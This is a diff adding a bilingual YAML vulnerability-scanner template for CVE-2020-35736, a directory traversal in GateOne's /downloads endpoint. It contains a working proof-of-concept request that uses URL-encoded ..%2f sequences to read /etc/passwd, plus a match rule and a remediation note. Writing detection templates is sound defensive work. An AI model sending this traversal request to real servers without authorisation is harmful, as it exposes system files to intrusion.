@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-gateone-downloads-traversal
+CVEId: "CVE-2020-35736"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/downloads/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "下载接口 URL 编码穿越读 /etc/passwd"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: "root:x"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 86
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [python]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "GateOne /downloads 目录穿越任意文件读取"
+    Description: |
+      GateOne Web 终端的 /downloads 下载接口对文件名未做归一化（CVE-2020-35736），URL 编码的 ..%2f 可穿越至系统任意文件。
+      判定依据：响应回显 /etc/passwd 的 root:x 条目；下载接口正常仅返回用户下载文件，出现 passwd 内容即证明穿越成功。
+    Solution: |
+      升级 GateOne；下载接口限定会话临时目录并归一化路径。
+  en:
+    Name: "GateOne /downloads Directory Traversal File Read"
+    Description: |
+      The /downloads handler of GateOne does not normalize filenames (CVE-2020-35736); URL-encoded ..%2f chains escape to arbitrary files.
+      Detection: the response echoes the root:x entry of /etc/passwd; the endpoint normally serves user downloads only, so passwd content proves traversal.
+    Solution: |
+      Upgrade GateOne; restrict downloads to session temp dirs and normalize paths.
